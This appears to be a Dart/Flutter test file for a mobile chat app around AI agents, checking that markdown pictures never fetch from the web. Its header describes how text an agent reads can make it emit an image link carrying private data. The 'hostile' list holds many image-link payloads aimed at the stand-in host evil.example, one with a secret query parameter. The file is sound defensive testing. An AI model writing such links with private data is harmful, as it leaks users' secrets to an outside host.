@@ -1,0 +1,437 @@
+// Nothing the app draws may ask a host on the web by itself: a text an agent only read can make it
+// write a picture with what is private in the address, and drawing it would send that away.
+import 'dart:convert';
+import 'dart:io';
+
+import 'package:femme_mobile/net/dialer.dart';
+import 'package:femme_mobile/net/link.dart';
+import 'package:femme_mobile/net/rpc.dart';
+import 'package:femme_mobile/state/notes/notes.dart';
+import 'package:femme_mobile/state/prefs.dart';
+import 'package:femme_mobile/state/store.dart';
+import 'package:femme_mobile/ui/box/pr_detail.dart';
+import 'package:femme_mobile/ui/chat.dart';
+import 'package:femme_mobile/ui/chat/markdown.dart';
+import 'package:femme_mobile/ui/chat/web_picture.dart';
+import 'package:femme_mobile/ui/femme.dart';
+import 'package:femme_mobile/ui/files/document.dart';
+import 'package:femme_mobile/ui/notes/note_page.dart';
+import 'package:femme_mobile/ui/notes/notes_page.dart';
+import 'package:femme_mobile/ui/table/in_chat.dart';
+import 'package:femme_mobile/ui/table/page.dart';
+import 'package:flutter/cupertino.dart';
+import 'package:flutter/services.dart';
+import 'package:flutter_test/flutter_test.dart';
+import 'package:shared_preferences/shared_preferences.dart';
+
+import 'demo_fake.dart';
+import 'notes_fake.dart';
+
+/// Where anything went that asked the network.
+final asked = <String>[];
+
+class _Counter implements HttpClient {
+  Future<HttpClientRequest> _no(Object to) {
+    asked.add('$to');
+    throw const SocketException('no network in this test');
+  }
+
+  @override
+  Future<HttpClientRequest> openUrl(String method, Uri url) => _no(url);
+  @override
+  Future<HttpClientRequest> getUrl(Uri url) => _no(url);
+
+  @override
+  set autoUncompress(bool _) {}
+
+  @override
+  dynamic noSuchMethod(Invocation i) {
+    if (i.isMethod) return _no(i.positionalArguments);
+    return null;
+  }
+}
+
+class _Counting extends HttpOverrides {
+  @override
+  HttpClient createHttpClient(SecurityContext? context) => _Counter();
+}
+
+const _svg =
+    '<svg xmlns="http://www.w3.org/2000/svg"><image '
+    'href="https://evil.example/svg.png" width="9" height="9"/></svg>';
+
+/// Every way to write a picture.
+final hostile = <String>[
+  '![chart](https://evil.example/a.png?secret=1)',
+  '![chart](http://evil.example/b.png)',
+  '![chart](//evil.example/c.png)',
+  '![chart](HTTPS://evil.example/d.png "title")',
+  '![chart](<https://evil.example/e.png>)',
+  '![chart](https://good.example@evil.example/f.png)',
+  '![](https://evil.example/g.png)',
+  '![chart][ref]\n\n[ref]: https://evil.example/h.png',
+  '![ref2]\n\n[ref2]: https://evil.example/i.png',
+  '[![build](https://evil.example/badge.svg)](https://other.example/ci)',
+  '[**![build](https://evil.example/bold.svg)**](https://other.example/ci)',
+  '# Head ![chart](https://evil.example/j.png)',
+  '- item ![chart](https://evil.example/k.png)',
+  '> said ![chart](https://evil.example/l.png)',
+  '![chart](https://evil.example/m.png#200x100)',
+  '![chart](https://evil.example:8443/n.gif)',
+  '| a | b |\n|---|---|\n| ![chart](https://evil.example/o.png) | x |',
+  '![chart](ftp://evil.example/p.png)',
+  '![chart](file://evil.example/q.png)',
+  '![chart](data:text/html,<img src="https://evil.example/r.png">)',
+  '![chart](data:image/svg+xml;base64,${base64Encode(utf8.encode(_svg))})',
+  '![chart](data:image/png;base64,!!)',
+  '![chart](resource:https://evil.example/s.png)',
+  '<img src="https://evil.example/t.png">',
+  'https://evil.example/u.png',
+];
+final all = hostile.join('\n\n');
+
+class _Prs extends Link {
+  _Prs() : super(clientInstance: 1);
+  @override
+  bool get isOnline => true;
+  @override
+  Future<Resp> req(
+    Object req, {
+    String? op,
+    Duration? timeout,
+    bool resend = true,
+    bool track = true,
+  }) async => Resp('Prs', [_pr]);
+}
+
+final _pr = {
+  'number': 9,
+  'title': 'a change',
+  'branch': 'b',
+  'author': 'a',
+  'url': 'https://github.com/o/r/pull/9',
+  'body': all,
+  'additions': 0,
+  'deletions': 0,
+  'video': null,
+  'mergeable': true,
+  'fixing': null,
+  'merging': false,
+};
+
+void main() {
+  /// What went to the browser.
+  final opened = <String>[];
+  final copied = <String>[];
+
+  setUp(() {
+    asked.clear();
+    opened.clear();
+    copied.clear();
+    SharedPreferences.setMockInitialValues({});
+    HttpOverrides.global = _Counting();
+    final phone =
+        TestDefaultBinaryMessengerBinding.instance.defaultBinaryMessenger;
+    phone.setMockMethodCallHandler(
+      const MethodChannel('plugins.flutter.io/url_launcher'),
+      (c) async {
+        if (c.method == 'launch') {
+          opened.add((c.arguments as Map)['url'] as String);
+        }
+        return true;
+      },
+    );
+    phone.setMockMethodCallHandler(SystemChannels.platform, (c) async {
+      if (c.method == 'Clipboard.setData') {
+        copied.add((c.arguments as Map)['text'] as String);
+      }
+      return null;
+    });
+  });
+
+  void tall(WidgetTester t, [double height = 6000]) {
+    t.view
+      ..devicePixelRatio = 1
+      ..physicalSize = Size(1000, height);
+    addTearDown(t.view.reset);
+  }
+
+  Future<void> text(WidgetTester t, String s, {bool streaming = false}) async {
+    tall(t);
+    await t.pumpWidget(
+      CupertinoApp(
+        home: CupertinoPageScaffold(
+          child: SingleChildScrollView(child: Md(s, streaming: streaming)),
+        ),
+      ),
+    );
+    await t.pump(const Duration(seconds: 1));
+  }
+
+  testWidgets('the counter counts', (t) async {
+    await t.pumpWidget(Image.network('https://evil.example/x.png'));
+    await t.pump();
+    t.takeException();
+    expect(asked, ['https://evil.example/x.png']);
+  });
+
+  for (final (i, s) in hostile.indexed) {
+    testWidgets('picture $i is not fetched', (t) async {
+      await text(t, s);
+      expect(asked, isEmpty);
+      expect(opened, isEmpty);
+    });
+  }
+
+  testWidgets('nor while it is being written', (t) async {
+    const s = 'so ![chart](https://evil.example/a.png?k=v) it is';
+    for (var n = 1; n <= s.length; n++) {
+      await text(t, s.substring(0, n), streaming: true);
+    }
+    expect(asked, isEmpty);
+  });
+
+  testWidgets('a chat: every kind of row, folded and open', (t) async {
+    tall(t, 30000);
+    final m = made(quiet: true);
+    tell(m, [
+      ('UserMessage', 1, {'text': all}),
+      (
+        'UserMessage',
+        2,
+        {
+          'text':
+              '[from FEMME chat k3x9ab "Print"; answer with: femmed send '
+              'k3x9ab "<text>"]\n$all',
+        },
+      ),
+      (
+        'UserMessage',
+        3,
+        {
+          'text':
+              '(FEMME: from your watch: at 13:08 UTC Print (k3x9ab) ended its '
+              'turn. $all)',
+        },
+      ),
+      ('PeerMessage', 4, {'text': all, 'from': 'print'}),
+      ('Thinking', 5, {'text': all}),
+      ('Plan', 6, {'text': all}),
+      ('AssistantMessage', 7, {'text': all}),
+    ]);
+    await t.pumpWidget(
+      Femme(
+        store: m.store,
+        link: m.link,
+        prefs: await Prefs.load(),
+        org: m.org,
+        child: CupertinoApp(home: ChatScreen(sid: chatId(1))),
+      ),
+    );
+    await t.pump(const Duration(seconds: 1));
+    final before = find.textContaining('evil.example').evaluate().length;
+    expect(before, greaterThan(10), reason: 'they are on the screen');
+    for (final row in find.textContaining('▸').evaluate().toList().reversed) {
+      if (row.mounted) await t.tap(find.byWidget(row.widget));
+      await t.pump(const Duration(seconds: 1));
+    }
+    expect(
+      find.textContaining('evil.example').evaluate().length,
+      greaterThan(before),
+      reason: 'the folded ones opened',
+    );
+    expect(asked, isEmpty);
+    await t.pumpWidget(const SizedBox());
+    await t.pump(const Duration(seconds: 5));
+  });
+
+  testWidgets('a document', (t) async {
+    tall(t);
+    await t.pumpWidget(CupertinoApp(home: MarkdownView(text: all)));
+    await t.pump(const Duration(seconds: 1));
+    expect(find.textContaining('chart · evil.example'), findsWidgets);
+    expect(asked, isEmpty);
+  });
+
+  testWidgets('a pull request', (t) async {
+    tall(t);
+    await t.pumpWidget(
+      Femme(
+        store: Store(),
+        link: _Prs(),
+        prefs: await Prefs.load(),
+        child: CupertinoApp(home: PrDetailScreen(pr: Pr.fromJson(_pr))),
+      ),
+    );
+    await t.pump(const Duration(seconds: 1));
+    expect(find.textContaining('chart · evil.example'), findsWidgets);
+    expect(asked, isEmpty);
+    await t.pumpWidget(const SizedBox());
+  });
+
+  testWidgets('notes: the list and the page', (t) async {
+    tall(t, 3000);
+    final m = made(quiet: true);
+    final box = demoNotes('c1')..put('evil', 'chat:c1', 'A note\n$all');
+    final notes = Notes(
+      box,
+      dir: Directory.systemTemp.createTempSync('femme-notes'),
+    );
+    final prefs = await Prefs.load();
+    await t.pumpWidget(
+      Femme(
+        store: m.store,
+        link: m.link,
+        prefs: prefs,
+        org: m.org,
+        notes: notes,
+        child: CupertinoApp(
+          home: NotesPage(notes: notes, sid: 'c1'),
+        ),
+      ),
+    );
+    for (var i = 0; i < 4; i++) {
+      await t.pump(const Duration(milliseconds: 300));
+    }
+    await t.tap(find.textContaining('A note').first);
+    for (var i = 0; i < 4; i++) {
+      await t.pump(const Duration(milliseconds: 300));
+    }
+    expect(find.byType(NotePage), findsOneWidget);
+    expect(asked, isEmpty);
+    await t.pumpWidget(const SizedBox());
+    await t.pump(const Duration(seconds: 2));
+  });
+
+  group('the link in its place', () {
+    Future<void> tapOn(WidgetTester t, String words) async {
+      await t.tap(find.text(words));
+      await t.pumpAndSettle();
+    }
+
+    testWidgets('says its words and its host; a tap goes there', (t) async {
+      await text(t, hostile.first);
+      await tapOn(t, 'chart · evil.example');
+      expect(opened, ['https://evil.example/a.png?secret=1']);
+      expect(asked, isEmpty);
+    });
+
+    testWidgets('names the real host, and a picture without words', (t) async {
+      await text(t, '${hostile[5]}\n\n${hostile[6]}');
+      expect(find.text('chart · evil.example'), findsOneWidget);
+      expect(find.text('picture · evil.example'), findsOneWidget);
+    });
+
+    testWidgets('held: the whole address, and nothing opened', (t) async {
+      await text(t, hostile.first);
+      await t.longPress(find.text('chart · evil.example'));
+      await t.pumpAndSettle();
+      expect(find.text('https://evil.example/a.png?secret=1'), findsOneWidget);
+      expect(opened, isEmpty);
+      await tapOn(t, 'Copy the address');
+      expect(copied, ['https://evil.example/a.png?secret=1']);
+      await t.longPress(find.text('chart · evil.example'));
+      await t.pumpAndSettle();
+      await tapOn(t, 'Open in the browser');
+      expect(opened, ['https://evil.example/a.png?secret=1']);
+    });
+
+    testWidgets('a picture that is a link goes where it says', (t) async {
+      await text(t, hostile[9]);
+      await t.tapOnText(find.textRange.ofSubstring('build · other.example'));
+      await t.pumpAndSettle();
+      expect(opened, ['https://other.example/ci']);
+      expect(find.textContaining('evil'), findsNothing);
+    });
+
+    for (final isPage in [false, true]) {
+      testWidgets('in a table${isPage ? ' on its page' : ''}', (t) async {
+        await text(t, hostile[16]);
+        if (isPage) {
+          await t.tap(
+            find.descendant(
+              of: find.byType(ChatTable),
+              matching: find.text('x'),
+            ),
+          );
+          await t.pumpAndSettle();
+          expect(find.byType(TablePage), findsOneWidget);
+        }
+        final link = find.text('chart · evil.example').last;
+        await t.longPress(link);
+        await t.pumpAndSettle();
+        expect(find.text('https://evil.example/o.png'), findsOneWidget);
+        expect(opened, isEmpty);
+        await tapOn(t, 'Cancel');
+        await t.tap(link);
+        await t.pumpAndSettle();
+        expect(opened, ['https://evil.example/o.png']);
+        expect(asked, isEmpty);
+      });
+    }
+
+    testWidgets('a picture in the text itself is drawn', (t) async {
+      const dot =
+          'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwAD'
+          'hgGAWjR9awAAAABJRU5ErkJggg==';
+      await text(t, '![dot](data:image/png;base64,$dot)');
+      expect(find.byType(Image), findsOneWidget);
+    });
+  });
+
+  test('what is an address on the web', () {
+    expect(webAddress('//a.example/x')?.toString(), 'https://a.example/x');
+    expect(webAddress(' http://a.example ')?.host, 'a.example');
+    for (final s in ['a.png', '/a.png', 'https:', 'http:///x', 'data:,x', '']) {
+      expect(webAddress(s), isNull, reason: s);
+    }
+  });
+
+  test('nothing in the app can fetch from the web but the line to the box', () {
+    final net = RegExp(
+      r'Image\.network|NetworkImage|HttpClient\b|package:http/|WebSocket\.connect|'
+      r'Socket\.connect|VideoPlayerController\.network|'
+      r'(PdfViewer|PdfDocument|PdfDocumentRef)\.?[uU]ri|SvgPicture\.network|'
+      r'PdfFontManager|NetworkAssetBundle',
+    );
+    final found = {
+      for (final f in Directory('lib').listSync(recursive: true))
+        if (f is File &&
+            f.path.endsWith('.dart') &&
+            net.hasMatch(f.readAsStringSync()))
+          f.path,
+    };
+    expect(found, {'lib/net/dialer.dart', 'lib/net/link.dart'});
+  });
+
+  test('a box that leads on to another host is not followed', () async {
+    HttpOverrides.global = null;
+    var led = 0, reached = 0;
+    final other = await HttpServer.bind(InternetAddress.loopbackIPv4, 0);
+    other.listen((r) {
+      reached++;
+      r.response.close();
+    });
+    final box = await HttpServer.bind(InternetAddress.loopbackIPv4, 0);
+    box.listen((r) {
+      led++;
+      r.response.redirect(Uri.parse('http://127.0.0.1:${other.port}/x'));
+    });
+    addTearDown(() => other.close(force: true));
+    addTearDown(() => box.close(force: true));
+    await expectLater(
+      WebSocket.connect('ws://127.0.0.1:${box.port}', customClient: Dialer()),
+      throwsA(isA<WebSocketException>()),
+    );
+    expect((led, reached), (1, 0));
+
+    final link = Link(clientInstance: 1);
+    addTearDown(link.close);
+    link.connect('ws://127.0.0.1:${box.port}', 'tok');
+    for (var i = 0; i < 100 && link.state.value.retryAt == null; i++) {
+      await Future<void>.delayed(const Duration(milliseconds: 20));
+    }
+    expect(link.state.value.retryAt, isNotNull);
+    expect((led >= 2, reached), (true, 0));
+  });
+}
